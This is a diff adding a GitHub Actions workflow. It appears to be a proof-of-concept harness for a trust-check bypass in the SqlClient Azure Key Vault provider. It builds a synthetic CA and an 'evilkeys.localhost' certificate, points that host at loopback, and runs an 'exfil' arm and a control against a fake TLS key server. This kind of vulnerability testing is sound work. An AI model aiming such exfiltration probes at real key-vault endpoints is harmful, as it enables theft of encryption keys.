@@ -1,0 +1,85 @@
+name: V4-H057 SqlClient AKV trusted-endpoint probe (inert, synthetic)
+
+on:
+  push:
+    branches: ['v4-h057-akvtrust-*']
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  v4-h057:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: Check out repository
+        uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Install .NET SDK 11.0.101 (served 11.0.1 train)
+        run: |
+          set -euo pipefail
+          curl -sSL https://dot.net/v1/dotnet-install.sh -o /tmp/dotnet-install.sh
+          bash /tmp/dotnet-install.sh --version 11.0.101 --install-dir "$HOME/dotnet11" --no-path
+          "$HOME/dotnet11/dotnet" --version
+          "$HOME/dotnet11/dotnet" --list-runtimes
+
+      - name: Environment
+        run: |
+          uname -a
+          openssl version || true
+          python3 --version
+
+      - name: Build served-package probe
+        working-directory: v4-h057/akvtrust
+        run: |
+          set -euo pipefail
+          export PATH="$HOME/dotnet11:$PATH"
+          export DOTNET_ROOT="$HOME/dotnet11"
+          dotnet build -c Release
+
+      - name: Guard decision table (served 8.0.0)
+        working-directory: v4-h057/akvtrust
+        run: |
+          set -euo pipefail
+          export PATH="$HOME/dotnet11:$PATH"
+          export DOTNET_ROOT="$HOME/dotnet11"
+          dotnet bin/Release/net11.0/akvprobe.dll guard
+
+      - name: Synthetic CA and evilkeys.localhost certificate
+        working-directory: v4-h057/akvtrust
+        run: |
+          set -euo pipefail
+          openssl req -x509 -newkey rsa:2048 -nodes -keyout ca.key -out ca.crt \
+            -days 2 -subj "/CN=V4-H057 synthetic test CA" >/dev/null 2>&1
+          openssl req -newkey rsa:2048 -nodes -keyout server.key -out server.csr \
+            -subj "/CN=evilkeys.localhost" >/dev/null 2>&1
+          printf 'subjectAltName=DNS:evilkeys.localhost\n' > ext.cnf
+          openssl x509 -req -in server.csr -CA ca.crt -CAkey ca.key -CAcreateserial \
+            -out server.crt -days 2 -extfile ext.cnf >/dev/null 2>&1
+          openssl verify -CAfile ca.crt server.crt
+          sudo sh -c 'echo "127.0.0.1 evilkeys.localhost" >> /etc/hosts'
+          getent hosts evilkeys.localhost
+
+      - name: Exfil and control against loopback TLS listener
+        working-directory: v4-h057/akvtrust
+        run: |
+          set -euo pipefail
+          export PATH="$HOME/dotnet11:$PATH"
+          export DOTNET_ROOT="$HOME/dotnet11"
+          rm -f server.log
+          python3 fake_akv_tls_challenge.py server.log 8899 server.crt server.key &
+          SRV=$!
+          trap 'kill $SRV 2>/dev/null || true' EXIT
+          sleep 2
+          echo "=== ARM: trusted keys.localhost, master key path host evilkeys.localhost ==="
+          SSL_CERT_FILE="$PWD/ca.crt" SSL_CERT_DIR=/nonexistent \
+            dotnet bin/Release/net11.0/akvprobe.dll exfil keys.localhost "https://evilkeys.localhost:8899/keys/k" || true
+          echo "=== NEGATIVE CONTROL: trusted safe.localhost, same path ==="
+          SSL_CERT_FILE="$PWD/ca.crt" SSL_CERT_DIR=/nonexistent \
+            dotnet bin/Release/net11.0/akvprobe.dll control safe.localhost "https://evilkeys.localhost:8899/keys/k" || true
+          sleep 2
+          echo "=== TLS SERVER LOG ==="
+          cat server.log 2>/dev/null || echo "(no requests logged)"
